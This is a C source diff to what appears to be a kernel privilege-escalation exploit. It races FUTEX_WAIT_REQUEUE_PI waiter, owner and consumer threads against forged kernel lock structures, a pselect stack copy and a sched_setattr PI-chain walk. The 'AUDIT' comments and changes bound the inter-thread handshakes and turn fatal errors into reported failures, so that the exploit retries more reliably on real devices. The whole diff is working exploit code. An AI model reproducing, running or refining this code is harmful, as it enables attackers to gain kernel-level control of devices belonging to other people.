@@ -1,6 +1,25 @@
 #include "common.h"
 
 #define SLIDE_MAX_ATTEMPTS 20
+/*
+ * AUDIT A-19 (round 25, 2026-12-12): iteration bounds for the inter-thread
+ * handshakes, at the 200 us poll granularity used below.
+ *
+ * SLIDE_HANDSHAKE_TICKS (10 s) covers the fast handshakes: waiter_tid,
+ * waiter_ready, owner_started. Those complete in microseconds on a healthy
+ * run, so a peer that has not published its flag after 10 s has died.
+ *
+ * SLIDE_GO_TICKS is deliberately much larger. slide_consume_go is only set
+ * inside slide_pselect_stack_copy(), which runs AFTER the waiter's
+ * FUTEX_WAIT_REQUEUE_PI has returned — and that call carries a
+ * SLIDE_WAIT_SECONDS (30 s) timeout on the miss path. So on a perfectly
+ * healthy run the consumer can legitimately wait ~30 s for the go signal;
+ * bounding that at 10 s aborted the consumer mid-attempt (observed on device
+ * 2026-12-12: "consume_begin/go never set (~10s)" while the waiter was still
+ * progressing normally). Give it the full requeue window plus margin.
+ */
+#define SLIDE_HANDSHAKE_TICKS 50000
+#define SLIDE_GO_TICKS (SLIDE_WAIT_SECONDS * 5000 + 50000)
 #define SLIDE_CONSUME_DELAY 2000
 #define SLIDE_CONSUME_USEC 0
 #define SLIDE_PSELECT_NFDS PSELECT_ROUTE_NFDS
@@ -196,15 +215,32 @@ void open_slide_selected_fds(fd_set *in, fd_set *out, fd_set *ex, int read_fd) {
   FD_SET(SLIDE_PSELECT_NFDS - 1, ex);
 }
 
-void slide_pselect_stack_copy(void) {
+/*
+ * AUDIT A-20 (round 25, 2026-12-12): returns int (0 = ok, -1 = could not build
+ * the fd-set/pipe scaffolding) instead of exiting.
+ *
+ * This runs in the waiter thread of the forked slide child. `pr_error` here
+ * used to kill the child from inside a thread that has already participated in
+ * the PI-lock choreography, so the child died without writing its 24-byte
+ * result and the parent could only conclude "attempt failed" after its 60 s
+ * select timeout — while boot_id had potentially already been dirtied.
+ * Returning -1 lets the child unwind deliberately and report.
+ */
+int slide_pselect_stack_copy(void) {
   if (!page_base || !fake_lock || !fake_w0) {
-    pr_error("slide pselect missing kernel page base=%016zx lock=%016zx w0=%016zx\n",
-             page_base, fake_lock, fake_w0);
-    return;
+    pr_warning("slide pselect missing kernel page base=%016zx lock=%016zx "
+               "w0=%016zx — cannot arm pselect\n",
+               page_base, fake_lock, fake_w0);
+    fsync(STDERR_FILENO);
+    return -1;
   }
 
   int pipefd[2] = {-1, -1};
-  SYSCHK(pipe(pipefd));
+  if (pipe(pipefd) != 0) {
+    pr_warning("slide pselect pipe failed errno=%d\n", errno);
+    fsync(STDERR_FILENO);
+    return -1;
+  }
   int block_fd = (int)syscall(SYS_timerfd_create, CLOCK_MONOTONIC, 0);
   if (block_fd < 0) {
     pr_warning("slide timerfd_create failed errno=%d; using pipe read end\n",
@@ -213,13 +249,15 @@ void slide_pselect_stack_copy(void) {
   }
   int high_read = fcntl(block_fd, F_DUPFD, SLIDE_PSELECT_NFDS + 16);
   if (high_read < 0) {
-    pr_error("slide pselect F_DUPFD read errno=%d\n", errno);
+    pr_warning("slide pselect F_DUPFD read errno=%d — cannot arm pselect\n",
+               errno);
+    fsync(STDERR_FILENO);
     if (block_fd != pipefd[0]) {
       close(block_fd);
     }
     close(pipefd[0]);
     close(pipefd[1]);
-    return;
+    return -1;
   }
 
   fd_set in;
@@ -297,6 +335,7 @@ void slide_pselect_stack_copy(void) {
   }
   close(pipefd[0]);
   close(pipefd[1]);
+  return 0;
 }
 
 void *slide_consumer_thread(void *arg __attribute__((unused))) {
@@ -317,14 +356,52 @@ void *slide_consumer_thread(void *arg __attribute__((unused))) {
    * behaviour was "wait forever", and turning a hang into a silent
    * mis-timed sched_setattr() would be worse than sleeping.
    */
-  int tid;
-  while (!(tid = atomic_load(&slide_waiter_tid))) {
+  /*
+   * AUDIT A-19 (round 25, 2026-12-12): bound these two handshakes.
+   *
+   * The D-3 note above says a bounded count was deliberately not used, because
+   * turning a hang into a *mis-timed* sched_setattr() would be worse than
+   * spinning. That reasoning holds for the sched_setattr timing, and it is
+   * preserved: the usleep(50000) window below is untouched. What it did not
+   * account for is the failure mode where the peer thread has DIED (it can —
+   * slide_waiter_thread/ slide_owner_thread still contain pr_error() paths),
+   * in which case no amount of waiting can ever satisfy the condition and the
+   * child wedges until the parent's 60 s select timeout reaps it.
+   *
+   * So: wait generously (10 s = far longer than any successful handshake takes)
+   * and only then give up. A healthy run never reaches the timeout, so the
+   * timing that D-3 protects is unaffected; a dead-peer run now fails the
+   * attempt quickly instead of burning 60 s.
+   */
+  int tid = 0;
+  for (int i = 0; i < SLIDE_HANDSHAKE_TICKS; i++) {
+    tid = atomic_load(&slide_waiter_tid);
+    if (tid) {
+      break;
+    }
     usleep(200);
   }
+  if (!tid) {
+    pr_warning("slide consumer: waiter tid never published (~%ds) — "
+               "abandoning this attempt\n", SLIDE_HANDSHAKE_TICKS / 5000);
+    fsync(STDERR_FILENO);
+    return NULL;
+  }
 
-  while (!atomic_load(&slide_consume_begin) ||
-         !atomic_load(&slide_consume_go)) {
+  int go_ok = 0;
+  for (int i = 0; i < SLIDE_GO_TICKS; i++) {
+    if (atomic_load(&slide_consume_begin) &&
+        atomic_load(&slide_consume_go)) {
+      go_ok = 1;
+      break;
+    }
     usleep(200);
+  }
+  if (!go_ok) {
+    pr_warning("slide consumer: consume_begin/go never set (~%ds) — "
+               "abandoning this attempt\n", SLIDE_GO_TICKS / 5000);
+    fsync(STDERR_FILENO);
+    return NULL;
   }
 
   /* a.so slide_consumer_thread: after go==1, usleep(50000) then ONE
@@ -372,8 +449,27 @@ void *slide_waiter_thread(void *arg __attribute__((unused))) {
   }
 
   atomic_store(&slide_waiter_ready, 1);
-  while (!atomic_load(&slide_owner_started)) {
-    usleep(1000);
+  /*
+   * AUDIT A-19: bounded. waiter and owner wait on each other's flags, so if the
+   * owner thread died before publishing (its FUTEX_LOCK_PI pr_error path above),
+   * this loop could never terminate and the whole attempt would wedge until the
+   * parent's 60 s timeout. A healthy handshake completes in microseconds.
+   */
+  {
+    int ok = 0;
+    for (int i = 0; i < SLIDE_HANDSHAKE_TICKS; i++) {
+      if (atomic_load(&slide_owner_started)) {
+        ok = 1;
+        break;
+      }
+      usleep(200);
+    }
+    if (!ok) {
+      pr_warning("slide waiter: owner never started (~%ds) — abandoning "
+                 "attempt\n", SLIDE_HANDSHAKE_TICKS / 5000);
+      fsync(STDERR_FILENO);
+      return NULL;
+    }
   }
 
   struct timespec timeout;
@@ -400,8 +496,20 @@ void *slide_waiter_thread(void *arg __attribute__((unused))) {
   /* Signal consumer to begin the sched_setattr PI-chain walk. */
   atomic_store(&slide_consume_begin, 1);
 
-  slide_pselect_stack_copy();
+  /*
+   * AUDIT A-20: on failure, still publish route_done so the consumer is not
+   * left waiting forever, then unwind this thread normally. The child will
+   * report a failed attempt; the parent counts it and retries.
+   */
+  int arm_ok = (slide_pselect_stack_copy() == 0);
   atomic_store(&slide_route_done, 1);
+
+  if (!arm_ok) {
+    pr_warning("slide waiter: pselect arming failed — attempt will report "
+               "failure\n");
+    fsync(STDERR_FILENO);
+    return NULL;
+  }
 
   for (;;) {
     /*
@@ -420,8 +528,26 @@ void *slide_owner_thread(void *arg __attribute__((unused))) {
     return NULL;
   }
 
-  while (!atomic_load(&slide_waiter_ready)) {
-    usleep(1000);
+  /*
+   * AUDIT A-19: bounded, same reasoning as the mirror-image wait in
+   * slide_waiter_thread — the two threads wait on each other's flags.
+   */
+  {
+    int ok = 0;
+    for (int i = 0; i < SLIDE_HANDSHAKE_TICKS; i++) {
+      if (atomic_load(&slide_waiter_ready)) {
+        ok = 1;
+        break;
+      }
+      usleep(200);
+    }
+    if (!ok) {
+      pr_warning("slide owner: waiter never became ready (~%ds) — "
+                 "abandoning attempt\n", SLIDE_HANDSHAKE_TICKS / 5000);
+      fsync(STDERR_FILENO);
+      slide_unlock_pi("pi_target", &slide_f_pi_target);
+      return NULL;
+    }
   }
 
   atomic_store(&slide_owner_started, 1);
